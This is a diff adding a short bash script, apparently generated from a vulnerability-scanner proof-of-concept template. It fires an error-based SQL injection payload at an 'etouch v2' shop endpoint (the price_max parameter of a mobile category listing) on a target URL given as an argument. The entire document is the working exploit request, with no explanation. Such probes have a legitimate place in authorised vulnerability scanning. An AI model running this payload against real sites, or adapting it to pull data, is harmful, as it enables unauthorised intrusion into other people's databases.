@@ -1,0 +1,6 @@
+#!/bin/bash
+# Converted from pocs\etouch-v2-sqli.yml
+
+
+echo "Using ./bin/httpie.exe to run rule r0..."
+./bin/httpie.exe GET "$1/upload/mobile/index.php?c=category&a=asynclist&price_max=1.0%20AND%20(SELECT%201%20FROM(SELECT%20COUNT(*),CONCAT(0x7e,md5(1),0x7e,FLOOR(RAND(0)*2))x%20FROM%20INFORMATION_SCHEMA.CHARACTER_SETS%20GROUP%20BY%20x)a)'"
